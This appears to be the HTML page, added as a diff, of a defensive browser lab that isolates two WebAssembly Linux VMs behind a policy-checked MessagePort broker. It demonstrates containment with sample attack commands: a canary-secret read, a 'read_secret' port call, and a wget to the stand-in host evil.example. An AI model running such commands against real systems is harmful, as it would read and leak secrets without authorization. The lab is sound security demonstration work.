@@ -1,0 +1,581 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>MessagePort Container Mesh — Two Browser Linux 7.x VMs Over Mediated Ports</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&family=Newsreader:opsz,wght@6..72,500;6..72,600&display=swap">
+  <link rel="stylesheet" href="/styles.css">
+  <script type="module" src="/app.js"></script>
+</head>
+<body>
+  <header class="topbar">
+    <div class="container topbar-inner">
+      <nav class="breadcrumb" aria-label="Primary essays and specifications">
+        <a href="https://aifoc.us/labs/browser-delivered-vms/" target="_blank" rel="noopener noreferrer">aifoc.us / Browser-Delivered VMs</a>
+        <span class="sep" aria-hidden="true">/</span>
+        <a href="https://unkernel.dev/" target="_blank" rel="noopener noreferrer">Unkernel</a>
+        <span class="sep" aria-hidden="true">·</span>
+        <a href="https://github.com/PaulKinlan/vm-messageport-container-mesh" target="_blank" rel="noopener noreferrer">GitHub</a>
+        <span class="sep" aria-hidden="true">·</span>
+        <a href="https://html.spec.whatwg.org/multipage/web-messaging.html#message-ports" target="_blank" rel="noopener noreferrer">MessagePort Spec</a>
+        <span class="sep" aria-hidden="true">·</span>
+        <a href="https://github.com/WebAssembly/js-promise-integration" target="_blank" rel="noopener noreferrer">Wasm JSPI</a>
+      </nav>
+      <div class="status-pills" aria-live="polite">
+        <span id="jspi-status-pill" class="pill pill-warn">JSPI: Checking…</span>
+        <span id="mesh-status-pill" class="pill pill-neutral">VMs: Stopped</span>
+        <span id="port-status-pill" class="pill pill-neutral">Port: Unwired</span>
+      </div>
+    </div>
+  </header>
+
+  <main class="container page-main">
+    <section class="hero" aria-labelledby="page-title">
+      <p class="kicker">Track 10 · Browser-Delivered Linux 7.x Container Fabric</p>
+      <h1 id="page-title">MessagePort Container Mesh</h1>
+      <p class="lede">
+        Running untrusted processing and sensitive data inside one shared container lets a compromised shell read sibling secrets directly. This lab boots <strong>two independent <a href="https://unkernel.dev/" target="_blank" rel="noopener noreferrer">Unkernel</a> Linux 7.x kernels</strong> (<code>ingest-vm</code> and <code>vault-vm</code>, 96 MiB RAM each) in separate <a href="https://developer.mozilla.org/en-US/docs/Web/API/Worker" target="_blank" rel="noopener noreferrer">Dedicated Workers</a> with zero external network interfaces, linked only through a policy-mediated <a href="https://developer.mozilla.org/en-US/docs/Web/API/MessageChannel" target="_blank" rel="noopener noreferrer"><code>MessageChannel</code></a> pipe—and lets you flip the broker to an <strong>Unfiltered Naive Relay</strong> to observe the exact boundary failure when policy checks are omitted.
+      </p>
+    </section>
+
+    <section class="why-callout" aria-label="Why this matters, what it enables, and how to test">
+      <div class="why-callout-grid">
+        <div class="why-callout-item">
+          <span class="why-label">Why this matters</span>
+          <p>A single Linux VM or shared Wasm runtime exposes every mounted file to any command inside it. Splitting untrusted input ingestion (<code>/work</code>) from private pricing and secrets (<code>/vault</code>) across two kernels removes filesystem overlap—and proves that the <code>MessagePort</code> policy broker, not just the transport channel, enforces least privilege.</p>
+        </div>
+        <div class="why-callout-item">
+          <span class="why-label">What this enables</span>
+          <p>Zero-server, multi-container browser workloads using real POSIX tools (<code>sh</code>, <code>awk</code>, <code>sha256sum</code>): Container A pipes CSV rows through <code>/run/kw/bin/port-call compute_totals</code>, Container B computes aggregates against private tables in <code>/vault</code>, and one click revokes the <code>MessagePort</code> immediately with <code>410 PORT_REVOKED</code>.</p>
+        </div>
+        <div class="why-callout-item">
+          <span class="why-label">How the experiments work</span>
+          <p>Click <strong>1. Boot Both Linux 7.x Containers</strong>, run <strong>2. Pipe Orders to Vault</strong>, then fire the <strong>3 Compromised-Container-A Attacks</strong> in both <em>Policy-Mediated Broker</em> and <em>Unfiltered Naive Relay</em> modes. Finish with <strong>4. Revoke Port &amp; Transferable Benchmark</strong>.</p>
+        </div>
+      </div>
+    </section>
+
+    <nav class="lab-jump-bar" aria-label="Quick section navigation">
+      <a class="jump-pill jump-pill-demo" href="#live-demo">&#9654; Live Interactive Mesh</a>
+      <a class="jump-pill jump-pill-code" href="#developer-code">&lt;/&gt; How This Is Set Up</a>
+    </nav>
+
+    <div id="live-demo" class="live-demo-anchor live-demo-stack" tabindex="-1">
+      <div id="jspi-warning-banner" class="warning-banner" hidden>
+        <strong>WebAssembly JSPI unavailable in this browser:</strong>
+        <span id="jspi-warning-text">Unkernel requires WebAssembly.Suspending (Chromium 137+ or Node 25+). The pure broker policy evaluator remains inspectable below.</span>
+      </div>
+
+      <section class="broker-bar panel" aria-labelledby="broker-control-heading">
+        <div class="broker-bar-inner">
+          <div>
+            <h2 id="broker-control-heading">MessagePort Broker Policy Mode</h2>
+            <p class="panel-sub">
+              Toggle between the hardened <strong>Policy-Mediated Broker</strong> (allowlist: <code>compute_totals</code>, <code>hash_payload</code>, <code>health</code>; path traversal guard; canary egress redaction) and the <strong>Unfiltered Naive Relay</strong> (<code>falsify_signal</code>).
+            </p>
+          </div>
+          <div class="broker-controls">
+            <div class="mode-toggle" role="radiogroup" aria-label="Broker policy mode">
+              <label class="mode-option">
+                <input type="radio" name="broker-mode" id="mode-policy" value="policy-mediated" checked>
+                <span>Policy-Mediated Broker</span>
+              </label>
+              <label class="mode-option mode-option-danger">
+                <input type="radio" name="broker-mode" id="mode-unfiltered" value="unfiltered-relay">
+                <span>Unfiltered Naive Relay</span>
+              </label>
+            </div>
+            <span id="broker-mode-pill" class="pill pill-ok">Mode: Policy-Mediated</span>
+          </div>
+        </div>
+      </section>
+
+      <section class="experiments-section" aria-labelledby="experiments-heading">
+        <div class="section-header">
+          <h2 id="experiments-heading">4 Live Container-Mesh Experiments</h2>
+          <span id="experiment-feedback" class="inline-status" aria-live="polite">Ready to boot two Linux 7.x kernels in Dedicated Workers.</span>
+        </div>
+
+        <div class="exp-grid">
+          <article class="exp-card">
+            <div class="exp-card-head">
+              <span class="exp-num">Experiment 1</span>
+              <span id="exp1-badge" class="pill pill-neutral">Idle</span>
+            </div>
+            <h3>Boot Two Independent Linux 7.x VMs</h3>
+            <p>
+              Spawns <code>ingest-vm</code> (<code>/work</code>) and <code>vault-vm</code> (<code>/vault</code>) in separate Dedicated Workers (96 MiB each, zero external NICs) and proves isolated hostnames, PIDs, and mount trees.
+            </p>
+            <div class="try-actions">
+              <button type="button" id="btn-boot-mesh" class="primary-btn">1. Boot Both Containers</button>
+              <button type="button" id="btn-verify-isolation" class="secondary-btn" disabled>Re-Probe Isolation</button>
+            </div>
+          </article>
+
+          <article class="exp-card">
+            <div class="exp-card-head">
+              <span class="exp-num">Experiment 2</span>
+              <span id="exp2-badge" class="pill pill-neutral">Requires Boot</span>
+            </div>
+            <h3>Cross-Container Linux Pipe over MessagePort</h3>
+            <p>
+              Executes <code>sh -c "cat /work/raw-orders.csv | port-call compute_totals"</code> in Container A; Container B runs real Linux <code>awk</code> + <code>sha256sum</code> against <code>/vault/pricing.json</code> and returns only totals.
+            </p>
+            <div class="try-actions">
+              <button type="button" id="btn-run-pipe" class="primary-btn" disabled>2. Run Cross-VM Pipe</button>
+              <button type="button" id="btn-port-ping" class="secondary-btn" disabled>Run port-ping</button>
+            </div>
+          </article>
+
+          <article class="exp-card">
+            <div class="exp-card-head">
+              <span class="exp-num">Experiment 3</span>
+              <span id="exp3-badge" class="pill pill-neutral">Requires Boot</span>
+            </div>
+            <h3>3 Compromised-Container-A Attacks</h3>
+            <p>
+              Fires direct <code>/vault</code> read (<code>ENOENT</code>), <code>port-call read_secret</code> (<code>403 POLICY_DENIED</code> vs Unfiltered Relay canary leak), and <code>wget https://evil.example</code> (no NIC).
+            </p>
+            <div class="try-actions">
+              <button type="button" id="btn-run-attacks" class="danger-btn" disabled>3. Fire All 3 Attacks</button>
+            </div>
+          </article>
+
+          <article class="exp-card">
+            <div class="exp-card-head">
+              <span class="exp-num">Experiment 4</span>
+              <span id="exp4-badge" class="pill pill-neutral">Requires Boot</span>
+            </div>
+            <h3>Live Port Revocation &amp; Transferable Benchmark</h3>
+            <p>
+              Calls <code>port.close()</code> live to verify immediate <code>410 PORT_REVOKED</code> cutoff, reconnects a fresh <code>MessageChannel</code>, and benchmarks zero-copy <code>ArrayBuffer</code> transfer vs cloned JSON.
+            </p>
+            <div class="try-actions">
+              <button type="button" id="btn-revoke-port" class="danger-btn" disabled>4A. Revoke Port</button>
+              <button type="button" id="btn-reconnect-port" class="secondary-btn" disabled>Reconnect Channel</button>
+              <button type="button" id="btn-run-benchmark" class="primary-btn" disabled>4B. Run Benchmark</button>
+            </div>
+          </article>
+        </div>
+      </section>
+
+      <section class="vm-panes-grid" aria-label="Container A and Container B live inspection consoles">
+        <article class="panel" aria-labelledby="ingest-heading">
+          <div class="panel-header">
+            <div>
+              <h2 id="ingest-heading">Container A: <code>ingest-vm</code> (Untrusted Input)</h2>
+              <p class="panel-sub">Dedicated Worker #1 · Mount: <code>/work</code> · Host commands: <code>port-call</code>, <code>port-ping</code> · NICs: <code>lo</code> only</p>
+            </div>
+            <span id="ingest-pill" class="pill pill-neutral">Stopped</span>
+          </div>
+
+          <div class="field">
+            <div class="label-row">
+              <label for="orders-csv-input">/work/raw-orders.csv (editable MemoryFs input)</label>
+              <button type="button" id="btn-sync-csv" class="secondary-btn small-btn" disabled>Write to /work</button>
+            </div>
+            <textarea id="orders-csv-input" rows="5">order_id,sku,qty,region
+ORD-1001,SKU-WIDGET,4,EU
+ORD-1002,SKU-SENSOR,2,US
+ORD-1003,SKU-RELAY,3,EU
+ORD-1004,SKU-WIDGET,5,APAC
+ORD-1005,SKU-SENSOR,1,US</textarea>
+          </div>
+
+          <form id="ingest-cmd-form" class="cmd-form">
+            <label for="ingest-cmd-input">Run shell command inside Container A (<code>sh -c</code>)</label>
+            <div class="cmd-row">
+              <input id="ingest-cmd-input" type="text" value="cat /work/raw-orders.csv | port-call compute_totals" autocomplete="off">
+              <button type="submit" id="btn-exec-ingest" class="primary-btn" disabled>Exec in A</button>
+            </div>
+            <div class="preset-row" role="group" aria-label="Container A command presets">
+              <button type="button" class="preset-btn" data-cmd="cat /work/raw-orders.csv | port-call compute_totals">pipe compute_totals</button>
+              <button type="button" class="preset-btn" data-cmd="cat /work/raw-orders.csv | port-call hash_payload">pipe hash_payload</button>
+              <button type="button" class="preset-btn" data-cmd="cat /vault/canary-secret.txt">Attack 1: cat /vault</button>
+              <button type="button" class="preset-btn" data-cmd="port-call read_secret /vault/canary-secret.txt">Attack 2: read_secret</button>
+              <button type="button" class="preset-btn" data-cmd="wget -T 2 -qO- https://evil.example">Attack 3: wget evil</button>
+              <button type="button" class="preset-btn" data-cmd="port-ping check">port-ping</button>
+            </div>
+          </form>
+
+          <div class="console-block">
+            <div class="preview-bar">
+              <span class="mono-label">Container A stdout / stderr</span>
+              <span id="ingest-exit-label" class="mono-label">exit: —</span>
+            </div>
+            <pre tabindex="0" class="code-view compact-pre"><code id="ingest-output" data-lang="auto">Click "1. Boot Both Containers" to start ingest-vm (Linux 7.x on WebAssembly).</code></pre>
+          </div>
+        </article>
+
+        <article class="panel" aria-labelledby="vault-heading">
+          <div class="panel-header">
+            <div>
+              <h2 id="vault-heading">Container B: <code>vault-vm</code> (Private Secrets)</h2>
+              <p class="panel-sub">Dedicated Worker #2 · Mount: <code>/vault</code> · Runs real Linux <code>awk</code> &amp; <code>sha256sum</code> · NICs: <code>lo</code> only</p>
+            </div>
+            <span id="vault-pill" class="pill pill-neutral">Stopped</span>
+          </div>
+
+          <div class="vault-files-grid">
+            <div class="vault-file-card">
+              <div class="vault-file-head">
+                <code>/vault/pricing.json</code>
+                <span class="pill pill-ok">Vault-Only</span>
+              </div>
+              <pre tabindex="0" class="code-view mini-pre"><code id="vault-pricing-view" data-lang="json">{
+  "SKU-WIDGET": 12.5,
+  "SKU-SENSOR": 45,
+  "SKU-RELAY": 19.75
+}</code></pre>
+            </div>
+            <div class="vault-file-card vault-file-secret">
+              <div class="vault-file-head">
+                <code>/vault/canary-secret.txt</code>
+                <span class="pill pill-danger">Canary Secret</span>
+              </div>
+              <pre tabindex="0" class="code-view mini-pre"><code id="vault-canary-view" data-lang="auto">CANARY_VAULT_SECRET_9f83c1a4_DO_NOT_EXFILTRATE</code></pre>
+            </div>
+          </div>
+
+          <div class="console-block">
+            <div class="preview-bar">
+              <span class="mono-label">Container B isolation proof &amp; execution trace</span>
+              <span id="vault-exec-label" class="mono-label">RPCs handled: 0</span>
+            </div>
+            <pre tabindex="0" class="code-view compact-pre"><code id="vault-output" data-lang="auto">Click "1. Boot Both Containers" to start vault-vm (Linux 7.x on WebAssembly).</code></pre>
+          </div>
+        </article>
+      </section>
+
+      <section class="results-grid" aria-label="Attack probe matrix and transfer benchmark results">
+        <article class="panel" aria-labelledby="attack-matrix-heading">
+          <div class="panel-header">
+            <div>
+              <h2 id="attack-matrix-heading">Compromised-Container-A Attack Matrix</h2>
+              <p class="panel-sub">Observed kernel &amp; broker verdicts from real commands executed inside <code>ingest-vm</code></p>
+            </div>
+            <button type="button" id="btn-run-attacks-inline" class="secondary-btn small-btn" disabled>Re-Run 3 Attacks</button>
+          </div>
+          <div class="table-wrap">
+            <table class="audit-table">
+              <thead>
+                <tr>
+                  <th scope="col">Attack Vector</th>
+                  <th scope="col">Boundary</th>
+                  <th scope="col">Status</th>
+                  <th scope="col">Observed Output</th>
+                </tr>
+              </thead>
+              <tbody id="attack-matrix-tbody">
+                <tr>
+                  <td><code>cat /vault/canary-secret.txt</code></td>
+                  <td>Kernel Mount</td>
+                  <td><span class="pill pill-neutral">Pending</span></td>
+                  <td>Boot VMs and run Experiment 3.</td>
+                </tr>
+                <tr>
+                  <td><code>port-call read_secret /vault/canary-secret.txt</code></td>
+                  <td>Port Broker</td>
+                  <td><span class="pill pill-neutral">Pending</span></td>
+                  <td>Compare Policy-Mediated vs Unfiltered Relay.</td>
+                </tr>
+                <tr>
+                  <td><code>wget -T 2 -qO- https://evil.example</code></td>
+                  <td>No Network</td>
+                  <td><span class="pill pill-neutral">Pending</span></td>
+                  <td>Verifies zero external NICs (<code>lo</code> only).</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+        </article>
+
+        <article class="panel" aria-labelledby="bench-heading">
+          <div class="panel-header">
+            <div>
+              <h2 id="bench-heading">MessagePort Transfer Benchmark</h2>
+              <p class="panel-sub">Cloned JSON vs zero-copy transferable <code>ArrayBuffer</code> piped into Container B <code>sha256sum</code></p>
+            </div>
+            <div class="btn-group">
+              <select id="bench-size-select" aria-label="Benchmark payload size">
+                <option value="65536">64 KiB</option>
+                <option value="262144" selected>256 KiB</option>
+                <option value="524288">512 KiB</option>
+              </select>
+              <button type="button" id="btn-run-bench-inline" class="secondary-btn small-btn" disabled>Run</button>
+            </div>
+          </div>
+          <pre tabindex="0" class="code-view compact-pre"><code id="benchmark-output" data-lang="json">Boot both VMs and click "4B. Run Benchmark" to compare structured-clone JSON against transferable ArrayBuffer (with source buffer byteLength === 0 detachment proof).</code></pre>
+        </article>
+      </section>
+
+      <section class="panel" aria-labelledby="wire-audit-heading">
+        <div class="panel-header">
+          <div>
+            <h2 id="wire-audit-heading">MessagePort Wire Audit Log</h2>
+            <p class="panel-sub">Every RPC frame traversing <code>public/lib/port-broker.js</code> between Container A and Container B</p>
+          </div>
+          <div class="btn-group">
+            <span id="wire-count-label" class="pill pill-neutral">0 frames</span>
+            <button type="button" id="btn-echo-audit" class="secondary-btn small-btn" disabled>Echo Latest to /api/audit-echo</button>
+            <button type="button" id="btn-clear-audit" class="secondary-btn small-btn">Clear Log</button>
+          </div>
+        </div>
+        <div class="table-wrap">
+          <table class="audit-table wire-audit-table">
+            <thead>
+              <tr>
+                <th scope="col">#</th>
+                <th scope="col">Direction</th>
+                <th scope="col">Operation</th>
+                <th scope="col">Mode</th>
+                <th scope="col">Transport</th>
+                <th scope="col">Bytes</th>
+                <th scope="col">Decision</th>
+                <th scope="col">Code</th>
+                <th scope="col">Time</th>
+                <th scope="col">Detail</th>
+              </tr>
+            </thead>
+            <tbody id="wire-audit-tbody">
+              <tr>
+                <td colspan="10">No MessagePort RPC frames recorded yet.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+        <p id="edge-echo-status" class="mono-label audit-echo-note">Edge audit echo idle (optional metadata-only echo to POST /api/audit-echo).</p>
+      </section>
+
+      <details class="glossary-panel">
+        <summary>Key terms &amp; further reading</summary>
+        <dl class="glossary-list">
+          <div class="glossary-entry">
+            <dt><a href="https://unkernel.dev/" target="_blank" rel="noopener noreferrer">Unkernel (Linux 7.x on WebAssembly)</a></dt>
+            <dd>A real Linux 7.x kernel compiled to WebAssembly that boots an isolated POSIX userland (<code>sh</code>, <code>awk</code>, <code>sha256sum</code>) directly inside a browser Dedicated Worker with zero server compute.</dd>
+          </div>
+          <div class="glossary-entry">
+            <dt><a href="https://github.com/WebAssembly/js-promise-integration" target="_blank" rel="noopener noreferrer">WebAssembly JSPI (<code>WebAssembly.Suspending</code>)</a></dt>
+            <dd>JavaScript Promise Integration allows synchronous WebAssembly kernel code to suspend cleanly on asynchronous host I/O such as 9p mounts and host command pipes without blocking the UI thread.</dd>
+          </div>
+          <div class="glossary-entry">
+            <dt><a href="https://html.spec.whatwg.org/multipage/web-messaging.html#message-ports" target="_blank" rel="noopener noreferrer">MessageChannel &amp; MessagePort</a></dt>
+            <dd>A pair of connected, transferable capability ports in the HTML Standard. Transferring each end into a separate Dedicated Worker creates a private point-to-point channel that can be closed immediately via <code>port.close()</code>.</dd>
+          </div>
+          <div class="glossary-entry">
+            <dt><a href="https://developer.mozilla.org/en-US/docs/Web/API/Web_Workers_API/Transferable_objects" target="_blank" rel="noopener noreferrer">Transferable <code>ArrayBuffer</code> (Zero-Copy)</a></dt>
+            <dd>Passing an <code>ArrayBuffer</code> in the <code>postMessage(msg, [buf])</code> transfer list moves memory ownership across worker threads without copying bytes, detaching the sender's view (<code>byteLength === 0</code>).</dd>
+          </div>
+          <div class="glossary-entry">
+            <dt><a href="https://github.com/pithings/unkernel" target="_blank" rel="noopener noreferrer">Unkernel Host Commands (<code>/run/kw/bin/*</code>)</a></dt>
+            <dd>Virtual binaries exposed inside the Linux guest's <code>$PATH</code> that stream guest <code>stdin</code>/<code>stdout</code>/<code>stderr</code> over vsock to JavaScript handlers—used here to bridge POSIX pipelines into <code>MessagePort</code> frames.</dd>
+          </div>
+          <div class="glossary-entry">
+            <dt><a href="https://developer.mozilla.org/en-US/docs/Web/API/Worker" target="_blank" rel="noopener noreferrer">Dedicated Worker Memory Isolation</a></dt>
+            <dd>Each Dedicated Worker executes in an independent JavaScript heap with its own linear <code>WebAssembly.Memory</code> and <code>MemoryFs</code> mount tree, ensuring Container A has no handle to Container B's <code>/vault</code>.</dd>
+          </div>
+        </dl>
+      </details>
+    </div>
+
+    <section class="concept-grid" aria-label="Core architecture concepts">
+      <article class="concept-card">
+        <h2>1. The Problem</h2>
+        <p>
+          Running untrusted input parsing alongside private pricing tables or credentials inside one Linux container grants ambient filesystem access: a single shell injection can run <code>cat /vault/canary-secret.txt</code> or open a network socket.
+        </p>
+      </article>
+      <article class="concept-card">
+        <h2>2. The Architecture</h2>
+        <p>
+          Two separate Unkernel Linux 7.x kernels boot inside independent Dedicated Workers with zero external network interfaces (<code>lo</code> only). Container A mounts only <code>/work</code>; Container B mounts only <code>/vault</code>. Their sole bridge is a <code>MessageChannel</code> pair mediated by <code>public/lib/port-broker.js</code>.
+        </p>
+      </article>
+      <article class="concept-card">
+        <h2>3. The Falsification Test</h2>
+        <p>
+          Switching the broker to <strong>Unfiltered Naive Relay</strong> proves why transport isolation alone is insufficient: without an explicit operation allowlist and egress canary guard, <code>port-call read_secret /vault/canary-secret.txt</code> exfiltrates Container B's secret across the port.
+        </p>
+      </article>
+    </section>
+
+    <figure class="diagram-card" aria-labelledby="arch-title">
+      <div class="arch-head">
+        <span class="arch-kicker">Architecture</span>
+        <span id="arch-title" class="arch-heading">Two browser-delivered Linux 7.x VMs bridged exclusively by a policy-mediated MessagePort</span>
+      </div>
+
+      <div class="arch-origin-zone">
+        <div class="arch-zone-label">Inside Browser Tab · Two Dedicated Workers · Zero External Network (lo only)</div>
+        <div class="arch-flow">
+          <section class="arch-node arch-node-client" aria-label="Container A ingest-vm">
+            <span class="arch-node-tag">Dedicated Worker #1</span>
+            <h3 class="arch-node-title">Container A: <code>ingest-vm</code></h3>
+            <code class="arch-code-pill">Linux 7.x · 96 MiB · MemoryFs /work</code>
+            <ul class="arch-bullets">
+              <li>Files: <code>/work/raw-orders.csv</code>, <code>/work/README.md</code></li>
+              <li>Host commands: <code>/run/kw/bin/port-call</code>, <code>port-ping</code></li>
+              <li>No <code>/vault</code> mount (<code>ENOENT</code>) &amp; no <code>eth0</code> NIC</li>
+            </ul>
+          </section>
+
+          <div class="arch-connector" aria-hidden="true">
+            <span class="arch-edge-label">MessagePort A</span>
+            <svg class="arch-arrow" viewBox="0 0 24 24" width="20" height="20" fill="none">
+              <path d="M12 4v14m0 0-5-5m5 5 5-5" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+          </div>
+
+          <section class="arch-node arch-node-broker" aria-label="MessagePort Policy Broker">
+            <span class="arch-node-tag">Policy Gate / Falsify Toggle</span>
+            <h3 class="arch-node-title">Port Broker <code class="arch-inline-file">public/lib/port-broker.js</code></h3>
+            <ol class="arch-steps">
+              <li>Reject closed channels with <code>410 PORT_REVOKED</code></li>
+              <li>Allowlist ops: <code>compute_totals</code>, <code>hash_payload</code>, <code>health</code></li>
+              <li>Block <code>read_secret</code>, <code>..</code>, and <code>/vault</code> args (<code>403</code>)</li>
+              <li>Transfer <code>ArrayBuffer</code> zero-copy &amp; scrub canary egress</li>
+            </ol>
+            <p class="arch-footnote">Switch to <strong>Unfiltered Naive Relay</strong> to test the falsification boundary.</p>
+          </section>
+
+          <div class="arch-connector" aria-hidden="true">
+            <span class="arch-edge-label">MessagePort B</span>
+            <svg class="arch-arrow" viewBox="0 0 24 24" width="20" height="20" fill="none">
+              <path d="M12 4v14m0 0-5-5m5 5 5-5" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+          </div>
+
+          <div class="arch-outcomes" aria-label="Container B outcomes">
+            <section class="arch-node arch-node-allow" aria-label="Container B vault-vm">
+              <span class="arch-status arch-status-allow">Dedicated Worker #2</span>
+              <h3 class="arch-node-title">Container B: <code>vault-vm</code></h3>
+              <code class="arch-code-pill arch-code-allow">Linux 7.x · 96 MiB · MemoryFs /vault</code>
+              <div class="arch-chip-row" aria-label="Vault tools and files">
+                <span class="arch-chip">/bin/awk</span>
+                <span class="arch-chip">/bin/sha256sum</span>
+                <span class="arch-chip">pricing.json</span>
+              </div>
+            </section>
+
+            <section class="arch-node arch-node-deny" aria-label="Isolated vault secret">
+              <span class="arch-status arch-status-deny">403 / 410 GUARDED</span>
+              <h3 class="arch-node-title">Private Canary: <code>canary-secret.txt</code></h3>
+              <code class="arch-code-pill arch-code-deny">Never exposed to ingest-vm</code>
+              <p class="arch-note">Blocked by kernel mount isolation, broker op allowlist, and egress redaction.</p>
+            </section>
+          </div>
+        </div>
+      </div>
+
+      <section class="arch-worker-bar" aria-label="Cloudflare Edge Worker">
+        <div class="arch-worker-head">
+          <h3 class="arch-worker-title">Cloudflare Edge Worker <code class="arch-inline-file">src/worker.ts</code> + Immutable WASM Assets</h3>
+          <span class="arch-worker-badge">Static Delivery</span>
+        </div>
+        <p class="arch-worker-desc">
+          Delivers HTML/JS/CSS with strict CSP (<code>wasm-unsafe-eval</code>, <code>worker-src 'self' blob:</code>, no <code>X-Frame-Options</code>) and serves <code>/vendor/unkernel/0.3.0-261202-b033dc7/unkernel.wasm</code> directly via static assets with <code>immutable</code> caching. Zero VM compute runs on the server.
+        </p>
+      </section>
+
+      <figcaption>
+        Both Linux 7.x kernels execute locally inside browser Dedicated Workers. Only structured RPC frames cross the mediated <code>MessageChannel</code>; optional metadata-only audit summaries can echo to <code>POST /api/audit-echo</code>.
+      </figcaption>
+    </figure>
+
+    <section id="developer-code" class="dev-blueprint" aria-label="How this lab is set up and developer code blueprint">
+      <div class="blueprint-header">
+        <span class="blueprint-eyebrow">How This Is Set Up</span>
+        <h2>Two-VM Dedicated Worker Wiring &amp; MessagePort Policy Broker</h2>
+        <p class="blueprint-intro">Replacing a single monolithic container (or an unfiltered RPC pipe) with two Unkernel Linux 7.x workers bridged by allowlisted, revocable <code>MessagePort</code> frames.</p>
+        <div class="blueprint-files" aria-label="Real implementation source files">
+          <span class="blueprint-files-label">Real source files:</span>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/vm-messageport-container-mesh/blob/main/public/container-worker.js" target="_blank" rel="noopener noreferrer">public/container-worker.js</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/vm-messageport-container-mesh/blob/main/public/lib/port-broker.js" target="_blank" rel="noopener noreferrer">public/lib/port-broker.js</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/vm-messageport-container-mesh/blob/main/public/app.js" target="_blank" rel="noopener noreferrer">public/app.js</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/vm-messageport-container-mesh/blob/main/src/worker.ts" target="_blank" rel="noopener noreferrer">src/worker.ts</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/vm-messageport-container-mesh/blob/main/tests/mesh-unkernel.test.mjs" target="_blank" rel="noopener noreferrer">tests/mesh-unkernel.test.mjs</a>
+        </div>
+      </div>
+
+      <div class="blueprint-compare">
+        <div class="blueprint-col">
+          <span class="blueprint-col-label blueprint-label-today">Single container or unfiltered relay (over-privileged)</span>
+          <pre class="code-view blueprint-code" tabindex="0"><code data-lang="js">// Monolithic VM mounts both untrusted input and secrets:
+const vm = await createKernel({
+  mounts: { "/work": ingestFs, "/vault": vaultFs },
+});
+// Any shell command can exfiltrate directly:
+await vm.exec("cat", ["/vault/canary-secret.txt"]);
+
+// Or an unfiltered MessagePort forwards arbitrary ops:
+portA.onmessage = (e) =&gt; portB.postMessage(e.data);</code></pre>
+        </div>
+        <div class="blueprint-col">
+          <span class="blueprint-col-label blueprint-label-future">Two Linux 7.x workers + mediated MessagePort broker</span>
+          <pre class="code-view blueprint-code" tabindex="0"><code data-lang="js">// Separate Dedicated Workers + zero-network Linux 7.x kernels:
+const chanA = new MessageChannel();
+const chanB = new MessageChannel();
+broker.attachPorts(chanA.port2, chanB.port1);
+
+ingestWorker.postMessage({ type: "worker:boot", role: "ingest" }, [chanA.port1]);
+vaultWorker.postMessage({ type: "worker:boot", role: "vault" }, [chanB.port2]);
+
+// Inside ingest-vm, POSIX pipelines cross the port cleanly:
+// sh -c "cat /work/raw-orders.csv | port-call compute_totals"
+// Instant cutoff: broker.revoke() -&gt; 410 PORT_REVOKED</code></pre>
+        </div>
+      </div>
+
+      <details class="blueprint-details">
+        <summary>Inspect Host Command Bridge (<code>/run/kw/bin/port-call</code>) &amp; Vault <code>awk</code> Execution</summary>
+        <pre class="code-view blueprint-code" tabindex="0"><code data-lang="js">// public/container-worker.js — Container A registers /run/kw/bin/port-call
+const vm = await createKernel({
+  kernel: "/vendor/unkernel/0.3.0-261202-b033dc7/unkernel.wasm",
+  memoryMiB: 96,
+  mounts: { "/work": memFs },
+  commands: {
+    "port-call": async (ctx) =&gt; {
+      const stdinBytes = await readStreamBytes(ctx.stdin);
+      const res = await sendIngestRpc(ctx.args[0], ctx.args.slice(1), stdinBytes);
+      // Zero-copy ArrayBuffer transfer: meshPort.postMessage(frame, [buf])
+      return { exitCode: res.ok ? 0 : 1 };
+    },
+  },
+});
+
+// Container B runs real Linux awk against /vault/pricing.json and stdin bytes:
+const awkRes = await vm.exec("awk", ["-F,", AWK_AGGREGATE_PROGRAM, "/vault/pricing.json", "-"], {
+  input: payloadBytes,
+});</code></pre>
+      </details>
+
+      <div class="blueprint-shifts">
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">What disappears</span>
+          <p>Shared filesystems between untrusted parsers and secret stores, server-side container orchestration for local pipelines, and ambient network egress from compute workers.</p>
+        </div>
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">What becomes explicit</span>
+          <p>Per-container <code>MemoryFs</code> mounts (<code>/work</code> vs <code>/vault</code>), allowlisted RPC operation names, zero-copy <code>ArrayBuffer</code> ownership transfer, egress canary scanning, and instant <code>port.close()</code> revocation.</p>
+        </div>
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">Platform gaps remaining</span>
+          <p>Unkernel depends on WebAssembly JSPI (<code>WebAssembly.Suspending</code>), which is shipping in Chromium 137+ and Node 25+ but not yet universally enabled across all mobile browsers; two 96 MiB kernels also reserve ~192 MiB of browser worker memory.</p>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer class="site-footer">
+    <div class="container footer-inner">
+      <p>
+        MessagePort Container Mesh · Two real Unkernel Linux 7.x VMs in browser Dedicated Workers ·
+        <a href="https://github.com/PaulKinlan/vm-messageport-container-mesh" target="_blank" rel="noopener noreferrer">Source Repository</a>
+      </p>
+    </div>
+  </footer>
+</body>
+</html>
